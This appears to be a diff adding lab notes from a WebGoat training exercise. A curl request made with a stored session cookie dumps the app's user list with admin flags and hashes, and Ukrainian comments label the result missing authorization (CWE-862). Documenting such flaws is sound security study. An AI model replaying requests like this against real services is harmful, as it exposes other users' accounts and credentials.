@@ -1,0 +1,15 @@
+$ curl -s -b jar.txt -H 'Content-Type: application/json' \
+      http://127.0.0.1:18080/WebGoat/access-control/users
+[ {
+  "username" : "Tom",     "admin" : false,
+  "userHash" : "Mydnhcy00j2b0m6SjmPz6PUxF9WIeO7tzm665GiZWCo="
+}, {
+  "username" : "Jerry",   "admin" : true,
+  "userHash" : "SVtOlaa+ER+w2eoIIVE5/77umvhcsh5V8UyDLUa1Itg="
+}, {
+  "username" : "Sylvester", "admin" : false,
+  "userHash" : "B5zhk70ZfZluvQ4smRl4nqCvdOTggMZtKS3TtTqIed0="
+} ]
+
+# звичайний користувач (не admin) отримав ПОВНИЙ перелік
+# облікових записів, у т.ч. адмінських – CWE-862
